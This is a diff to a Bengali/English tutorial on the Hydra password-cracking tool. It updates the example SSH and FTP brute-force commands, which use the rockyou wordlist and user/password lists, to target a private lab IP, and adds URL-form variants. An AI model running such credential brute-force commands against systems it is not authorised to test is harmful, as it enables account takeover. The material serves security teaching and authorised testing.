@@ -318,14 +318,20 @@ hydra [OPTIONS] <target_ip_or_domain> <protocol>
 SSH (একটি ইউজারনেম ও পাসওয়ার্ড লিস্ট)
 
 ```bash
-hydra -l admin -P /usr/share/wordlists/rockyou.txt -t 4 192.168.1.10 ssh
+hydra -l admin -P /usr/share/wordlists/rockyou.txt -t 4 192.168.142.129 ssh
+```
+```bash
+hydra -l admin -P /usr/share/wordlists/rockyou.txt -t 4 ssh://192.168.142.129 
 ```
 
 ## 3. FTP (Username List & Password List) ##
 FTP (ইউজারনেম লিস্ট ও পাসওয়ার্ড লিস্ট)
 
 ```bash
-hydra -L users.txt -P passwords.txt 192.168.1.10 ftp
+hydra -L users.txt -P passwords.txt 192.168.142.129 ftp
+```
+```bash
+hydra -L users.txt -P passwords.txt ftp://192.168.142.129 
 ```
 
 ## 4. HTTP POST Form (Web Login Page) ##
